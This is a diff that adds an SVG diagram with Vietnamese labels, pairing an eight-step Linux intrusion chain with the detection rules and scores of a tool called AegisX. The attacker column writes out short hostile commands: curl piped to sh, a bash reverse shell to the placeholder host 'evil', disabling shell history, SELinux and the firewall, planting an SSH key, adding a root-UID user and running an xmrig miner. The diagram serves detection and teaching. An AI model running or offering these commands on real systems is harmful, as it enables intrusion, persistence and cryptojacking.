@@ -1,0 +1,61 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1120" height="560" viewBox="0 0 1120 560"><rect width="1120" height="560" fill="#ffffff"/><defs><marker id="arrow" markerWidth="10" markerHeight="10" refX="7.5" refY="3" orient="auto"><path d="M0,0 L7.5,3 L0,6 Z" fill="#4A4A4A"/></marker><marker id="arrowS" markerWidth="10" markerHeight="10" refX="0.5" refY="3" orient="auto"><path d="M7.5,0 L0,3 L7.5,6 Z" fill="#4A4A4A"/></marker></defs>
+<text x="300" y="36" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#1F4E79" text-anchor="middle" dominant-baseline="middle">Kẻ tấn công (chuỗi 8 bước)</text>
+<text x="840" y="36" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#1F4E79" text-anchor="middle" dominant-baseline="middle">AegisX phát hiện</text>
+<rect x="40" y="62" width="40" height="42" rx="6" fill="#1F4E79" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="83" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">0</text>
+<rect x="95" y="62" width="420" height="42" rx="6" fill="#FFFFFF" stroke="#8A8A8A" stroke-width="1.6"/>
+<text x="305.0" y="83.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">curl … | sh  (tải payload)</text>
+<line x1="515" y1="83" x2="600" y2="83" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="62" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="83.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">DOWNLOAD_PIPE_SHELL · 75</text>
+<rect x="40" y="120" width="40" height="42" rx="6" fill="#1F4E79" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="141" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">1</text>
+<rect x="95" y="120" width="420" height="42" rx="6" fill="#FFFFFF" stroke="#8A8A8A" stroke-width="1.6"/>
+<text x="305.0" y="141.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">bash -i &gt;&amp; /dev/tcp/evil/4444</text>
+<line x1="515" y1="141" x2="600" y2="141" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="120" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="141.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">BASH_SOCKET_SHELL · 90 → Incident</text>
+<rect x="40" y="178" width="40" height="42" rx="6" fill="#1F4E79" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="199" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">2</text>
+<rect x="95" y="178" width="420" height="42" rx="6" fill="#FFFFFF" stroke="#8A8A8A" stroke-width="1.6"/>
+<text x="305.0" y="199.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">unset HISTFILE</text>
+<line x1="515" y1="199" x2="600" y2="199" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="178" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="199.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">SHELL_HISTORY_DISABLE · 35</text>
+<rect x="40" y="236" width="40" height="42" rx="6" fill="#1F4E79" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="257" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">3</text>
+<rect x="95" y="236" width="420" height="42" rx="6" fill="#FFFFFF" stroke="#8A8A8A" stroke-width="1.6"/>
+<text x="305.0" y="257.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">setenforce 0 ; ufw disable</text>
+<line x1="515" y1="257" x2="600" y2="257" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="236" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="257.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">SELINUX / FIREWALL · 85 / 60</text>
+<rect x="40" y="294" width="40" height="42" rx="6" fill="#1F4E79" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="315" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">4</text>
+<rect x="95" y="294" width="420" height="42" rx="6" fill="#FFFFFF" stroke="#8A8A8A" stroke-width="1.6"/>
+<text x="305.0" y="315.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">echo KEY &gt;&gt; authorized_keys</text>
+<line x1="515" y1="315" x2="600" y2="315" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="294" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="315.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">SSH_AUTHORIZED_KEYS · 85</text>
+<rect x="40" y="352" width="40" height="42" rx="6" fill="#1F4E79" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="373" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">5</text>
+<rect x="95" y="352" width="420" height="42" rx="6" fill="#FFFFFF" stroke="#8A8A8A" stroke-width="1.6"/>
+<text x="305.0" y="373.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">useradd -o -u 0 svc</text>
+<line x1="515" y1="373" x2="600" y2="373" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="352" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="373.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">ROOT_USER_ADD · 85</text>
+<rect x="40" y="410" width="40" height="42" rx="6" fill="#1F4E79" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="431" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">6</text>
+<rect x="95" y="410" width="420" height="42" rx="6" fill="#FFFFFF" stroke="#8A8A8A" stroke-width="1.6"/>
+<text x="305.0" y="431.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">chattr +i /tmp/.x/xmrig</text>
+<line x1="515" y1="431" x2="600" y2="431" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="410" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="431.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">FILE_IMMUTABLE_SET · 50</text>
+<rect x="40" y="468" width="40" height="42" rx="6" fill="#C0392B" stroke="#1F4E79" stroke-width="0"/>
+<text x="60" y="489" font-family="Arial, Helvetica, sans-serif" font-size="15" font-weight="bold" fill="#FFFFFF" text-anchor="middle" dominant-baseline="middle">7</text>
+<rect x="95" y="468" width="420" height="42" rx="6" fill="#FDEBEB" stroke="#C0392B" stroke-width="1.6"/>
+<text x="305.0" y="489.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">xmrig -o stratum+tcp://…  (MỤC TIÊU)</text>
+<line x1="515" y1="489" x2="600" y2="489" stroke="#4A4A4A" stroke-width="1.8" marker-end="url(#arrow)"/>
+<rect x="600" y="468" width="480" height="42" rx="6" fill="#EAF2FB" stroke="#1F4E79" stroke-width="1.6"/>
+<text x="840.0" y="489.0" font-family="Arial, Helvetica, sans-serif" font-size="13.5" font-weight="normal" fill="#1A1A1A" text-anchor="middle" dominant-baseline="middle">STRATUM_MINER · 60</text>
+<text x="560" y="540" font-family="Arial, Helvetica, sans-serif" font-size="12.5" font-weight="normal" font-style="italic" fill="#5A5A5A" text-anchor="middle" dominant-baseline="middle">Phát hiện ngay từ BƯỚC 0; mục tiêu (đào tiền) mãi bước 7 — mỗi dòng là một cơ hội cắt chuỗi</text>
+</svg>
